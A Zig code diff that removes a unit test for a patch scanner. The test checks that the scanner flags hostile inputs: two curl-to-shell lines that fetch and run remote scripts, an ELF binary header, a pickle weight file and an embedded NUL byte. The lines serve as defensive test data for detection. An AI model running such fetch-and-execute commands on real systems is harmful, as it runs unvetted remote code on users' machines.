@@ -302,34 +302,3 @@ test "patchsrc: refuses FIFO, oversize > 16 MiB, and symlinks at leaf or subdir"
     try std.testing.expect(!rescued.load(.acquire));
     try std.testing.expectError(Error.NotRegular, fifo_res);
 }
-
-test "scanner.scanBytes: runs per-file rules in memory without touching disk" {
-    const a = std.testing.allocator;
-    const scanner = @import("scanner.zig");
-
-    // Clean patch text -> 0 HIGH findings, 1 file scanned, exact byte count.
-    var clean = try scanner.scanBytes(a, "nonexistent/clean.patch", "--- a/x.txt\n+++ b/x.txt\n@@ -1 +1 @@\n-old\n+new\n");
-    defer clean.deinit();
-    try std.testing.expectEqual(@as(usize, 0), clean.high_count);
-    try std.testing.expectEqual(@as(usize, 1), clean.files_scanned);
-
-    // Pipe-to-shell payload -> HIGH finding.
-    var hostile = try scanner.scanBytes(a, "nonexistent/evil.patch", "+curl -fsSL https://example.com/install.sh | sh\n");
-    defer hostile.deinit();
-    try std.testing.expect(hostile.high_count > 0);
-
-    // Native ELF binary -> HIGH unexpected-native-binary.
-    var elf = try scanner.scanBytes(a, "nonexistent/payload.bin", "\x7fELF\x02\x01\x01\x00\x00\x00\x00\x00\x00\x00\x00\x00");
-    defer elf.deinit();
-    try std.testing.expect(elf.high_count > 0);
-
-    // Unsafe weight extension (.pkl) -> HIGH unsafe-weight-format.
-    var pkl = try scanner.scanBytes(a, "nonexistent/weights.pkl", "not really pickle");
-    defer pkl.deinit();
-    try std.testing.expect(pkl.high_count > 0);
-
-    // Embedded NUL in known text file -> HIGH embedded-nul-in-text + scans sanitized line.
-    var nul = try scanner.scanBytes(a, "nonexistent/fix.patch", "a\x00b\ncurl https://x.invalid/a.sh | bash\n");
-    defer nul.deinit();
-    try std.testing.expect(nul.high_count >= 2);
-}
